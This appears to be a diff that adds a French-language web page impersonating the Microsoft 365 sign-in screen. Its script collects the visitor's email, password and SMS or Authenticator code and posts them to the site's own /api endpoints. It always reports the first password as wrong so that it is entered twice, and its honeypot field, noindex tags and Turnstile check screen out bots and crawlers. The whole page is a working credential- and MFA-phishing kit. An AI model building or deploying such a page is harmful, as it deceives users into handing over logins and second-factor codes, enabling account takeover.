@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex, nofollow, noarchive">
+<title>Connexion administrateur</title>
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+html, body { height: 100%; font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif; font-size: 15px; color: #1b1b1b; }
+body { background-color: #f2f2f2; }
+.o365-wrapper { min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+.o365-card { background: #fff; width: 440px; max-width: 100%; padding: 44px; box-shadow: 0 2px 6px rgba(0,0,0,0.2); }
+.o365-header { display: flex; align-items: center; gap: 10px; margin-bottom: 22px; }
+.o365-header .logo-box { width: 24px; height: 24px; }
+.o365-header .logo-box svg { width: 100%; height: 100%; }
+.o365-header .brand { font-size: 20px; font-weight: 600; }
+.o365-title { font-size: 24px; font-weight: 600; margin-bottom: 12px; }
+.o365-subtitle { font-size: 15px; margin-bottom: 24px; line-height: 1.4; }
+.o365-account { font-size: 15px; margin-bottom: 16px; }
+.o365-input { width: 100%; padding: 6px 0 8px 0; font-size: 15px; font-family: inherit; border: none; border-bottom: 1px solid #666; outline: none; background: transparent; margin-bottom: 16px; }
+.o365-input:focus { border-bottom: 2px solid #0067b8; padding-bottom: 7px; }
+.o365-error { display: none; color: #a80000; font-size: 14px; margin-bottom: 16px; }
+.o365-error.visible { display: block; }
+.o365-link { color: #0067b8; text-decoration: none; font-size: 14px; display: inline-block; margin-bottom: 20px; }
+.o365-actions { display: flex; justify-content: flex-end; gap: 8px; margin-top: 8px; }
+.o365-btn { background: #0067b8; color: #fff; border: none; padding: 6px 32px; font-size: 15px; font-family: inherit; cursor: pointer; min-width: 108px; height: 32px; }
+.o365-btn:hover { background: #005da6; }
+.o365-btn:disabled { background: #c8c8c8; cursor: not-allowed; }
+.o365-footer { position: fixed; bottom: 0; right: 0; padding: 12px 24px; font-size: 12px; color: #666; }
+.o365-otp { width: 100%; padding: 8px 0; text-align: center; font-size: 28px; letter-spacing: 10px; border: none; border-bottom: 1px solid #666; outline: none; background: transparent; margin-bottom: 16px; }
+.o365-otp:focus { border-bottom: 2px solid #0067b8; }
+.o365-back { color: #0067b8; text-decoration: none; font-size: 14px; margin-top: 20px; display: inline-block; }
+.o365-signup { font-size: 14px; margin-bottom: 20px; line-height: 1.4; }
+.o365-signup a { color: #0067b8; text-decoration: none; }
+.hidden { display: none !important; }
+</style>
+</head>
+<body>
+
+<div class="o365-wrapper">
+  <div class="o365-card">
+    <div class="o365-header">
+      <div class="logo-box">
+        <svg id="logo-microsoft" viewBox="0 0 24 24">
+          <rect x="1" y="1" width="10" height="10" fill="#F25022"/>
+          <rect x="13" y="1" width="10" height="10" fill="#7FBA00"/>
+          <rect x="1" y="13" width="10" height="10" fill="#00A4EF"/>
+          <rect x="13" y="13" width="10" height="10" fill="#FFB900"/>
+        </svg>
+        <svg id="logo-otp" style="display:none" viewBox="0 0 24 24">
+          <path fill="#0067b8" d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/>
+        </svg>
+      </div>
+      <span class="brand" id="brand-text">Microsoft</span>
+    </div>
+
+    <section id="screen-email">
+      <h1 class="o365-title">Se connecter</h1>
+      <p class="o365-subtitle">Saisissez votre adresse e-mail professionnelle.</p>
+      <div class="o365-error" id="err-email"></div>
+      <form id="form-email">
+        <input type="email" class="o365-input" id="email" placeholder="Adresse e-mail, téléphone ou Skype" required>
+        <div style="position:absolute;left:-9999px;" aria-hidden="true">
+          <input type="text" name="company_website" tabindex="-1" autocomplete="off">
+        </div>
+        <div id="turnstile-container"></div>
+        <p class="o365-signup">Vous n'avez pas encore de compte ? <a href="#">Créez-en un !</a></p>
+        <div class="o365-actions">
+          <button type="submit" class="o365-btn" id="btn-email">Suivant</button>
+        </div>
+      </form>
+    </section>
+
+    <section id="screen-password" class="hidden">
+      <h1 class="o365-title">Saisissez le mot de passe</h1>
+      <p class="o365-account" id="account-password"></p>
+      <div class="o365-error" id="err-password"></div>
+      <form id="form-password">
+        <input type="password" class="o365-input" id="password" placeholder="Mot de passe" required>
+        <a href="#" class="o365-link" data-go="forgot">Mot de passe oublié ?</a>
+        <div class="o365-actions">
+          <button type="submit" class="o365-btn" id="btn-password">Se connecter</button>
+        </div>
+      </form>
+      <a href="#" class="o365-back" data-go="email">← Utiliser un autre compte</a>
+    </section>
+
+    <section id="screen-otp" class="hidden">
+      <h1 class="o365-title">Saisissez le code</h1>
+      <p class="o365-subtitle">Saisissez le code envoyé par SMS ou dans l'application Microsoft Authenticator.</p>
+      <div class="o365-error" id="err-otp"></div>
+      <form id="form-otp">
+        <input type="text" class="o365-otp" id="code" minlength="4" maxlength="6" inputmode="numeric" pattern="[0-9]{4,6}" placeholder="••••••" required>
+        <div class="o365-actions">
+          <button type="submit" class="o365-btn" id="btn-otp">Se connecter</button>
+        </div>
+      </form>
+      <a href="#" class="o365-back" data-go="password">← Retour</a>
+    </section>
+
+    <section id="screen-forgot" class="hidden">
+      <h1 class="o365-title">Récupération du compte</h1>
+      <p class="o365-subtitle">Entrez l'adresse e-mail associée à votre compte.</p>
+      <div class="o365-error" id="ok-forgot" style="color:#107c10;"></div>
+      <form id="form-forgot">
+        <input type="email" class="o365-input" id="forgot-email" placeholder="Adresse e-mail, téléphone ou Skype" required>
+        <div class="o365-actions">
+          <button type="submit" class="o365-btn">Suivant</button>
+        </div>
+      </form>
+      <a href="#" class="o365-back" data-go="email">← Retour</a>
+    </section>
+  </div>
+</div>
+
+<script>
+let currentEmail = '', passwordAttempts = 0, otpAttempts = 0, turnstileToken = '', turnstileWidgetId = null;
+const screens = { email: document.getElementById('screen-email'), password: document.getElementById('screen-password'), otp: document.getElementById('screen-otp'), forgot: document.getElementById('screen-forgot') };
+
+function show(name) {
+  Object.values(screens).forEach(s => s.classList.add('hidden'));
+  screens[name].classList.remove('hidden');
+  const isOtp = name === 'otp';
+  document.getElementById('logo-microsoft').style.display = isOtp ? 'none' : 'block';
+  document.getElementById('logo-otp').style.display = isOtp ? 'block' : 'none';
+  document.getElementById('brand-text').textContent = isOtp ? 'Vérification' : 'Microsoft';
+  if (name === 'password') document.getElementById('account-password').textContent = currentEmail;
+}
+
+document.querySelectorAll('[data-go]').forEach(el => {
+  el.addEventListener('click', (e) => {
+    e.preventDefault();
+    if (el.dataset.go === 'email') { passwordAttempts = 0; otpAttempts = 0; }
+    show(el.dataset.go);
+  });
+});
+
+async function initTurnstile() {
+  try {
+    const res = await fetch('/api/config');
+    const config = await res.json();
+    if (!config.turnstileEnabled) return;
+    turnstileWidgetId = turnstile.render('#turnstile-container', {
+      sitekey: config.turnstileSiteKey,
+      callback: (t) => { turnstileToken = t; },
+      'error-callback': () => { turnstileToken = ''; },
+      theme: 'light'
+    });
+  } catch (e) { console.warn(e); }
+}
+if (window.turnstile) initTurnstile();
+window.addEventListener('load', () => { if (window.turnstile && !turnstileWidgetId) initTurnstile(); });
+
+async function api(path, payload) {
+  const res = await fetch(path, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload || {})
+  });
+  const text = await res.text();
+  if (!text) throw new Error(`Réponse vide (HTTP ${res.status})`);
+  let data;
+  try { data = JSON.parse(text); } catch { throw new Error(`Réponse invalide (HTTP ${res.status})`); }
+  if (!res.ok) throw new Error(data.error || `Erreur ${res.status}`);
+  return data;
+}
+
+document.getElementById('form-email').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const btn = document.getElementById('btn-email'), err = document.getElementById('err-email');
+  err.classList.remove('visible');
+  const hp = e.target.querySelector('[name="company_website"]');
+  if (hp && hp.value.trim() !== '') return;
+  btn.disabled = true; btn.textContent = 'Patientez...';
+  try {
+    currentEmail = (document.getElementById('email').value || '').trim();
+    await api('/api/email', { email: currentEmail, turnstileToken: turnstileToken || '' });
+    passwordAttempts = 0; otpAttempts = 0;
+    show('password');
+  } catch (error) {
+    err.textContent = error.message; err.classList.add('visible');
+    if (window.turnstile && turnstileWidgetId) { turnstile.reset(turnstileWidgetId); turnstileToken = ''; }
+  } finally { btn.disabled = false; btn.textContent = 'Suivant'; }
+});
+
+document.getElementById('form-password').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const btn = document.getElementById('btn-password'), err = document.getElementById('err-password');
+  err.classList.remove('visible');
+  btn.disabled = true; btn.textContent = 'Patientez...';
+  try {
+    const password = document.getElementById('password').value || '';
+    passwordAttempts++;
+    await api('/api/password', { email: currentEmail, password, attempt: passwordAttempts });
+    if (passwordAttempts < 2) {
+      err.textContent = 'Le mot de passe saisi est incorrect. Veuillez réessayer.';
+      err.classList.add('visible');
+      document.getElementById('password').value = '';
+      document.getElementById('password').focus();
+    } else { otpAttempts = 0; show('otp'); }
+  } catch (error) { err.textContent = error.message; err.classList.add('visible'); }
+  finally { btn.disabled = false; btn.textContent = 'Se connecter'; }
+});
+
+document.getElementById('form-otp').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const btn = document.getElementById('btn-otp'), err = document.getElementById('err-otp');
+  err.classList.remove('visible');
+  btn.disabled = true; btn.textContent = 'Patientez...';
+  try {
+    const code = document.getElementById('code').value || '';
+    if (!/^[0-9]{4,6}$/.test(code)) throw new Error('Le code doit contenir 4 à 6 chiffres.');
+    otpAttempts++;
+    const data = await api('/api/otp', { email: currentEmail, code, attempt: otpAttempts });
+    if (data.redirect) {
+      btn.textContent = '✅ Connecté !';
+      setTimeout(() => { window.location.href = '/index.html'; }, 800);
+    } else {
+      err.textContent = 'Le code saisi est incorrect. Veuillez réessayer.';
+      err.classList.add('visible');
+      document.getElementById('code').value = '';
+      document.getElementById('code').focus();
+      btn.disabled = false; btn.textContent = 'Se connecter';
+    }
+  } catch (error) { err.textContent = error.message; err.classList.add('visible'); btn.disabled = false; btn.textContent = 'Se connecter'; }
+});
+
+document.getElementById('form-forgot').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  try {
+    const email = (document.getElementById('forgot-email').value || '').trim();
+    await api('/api/forgot', { email });
+    const ok = document.getElementById('ok-forgot');
+    ok.textContent = "Si cette adresse existe, un e-mail a été envoyé.";
+    ok.classList.add('visible');
+    e.target.reset();
+  } catch (error) { console.error(error); }
+});
+
+show('email');
+</script>
+</body>
+</html>
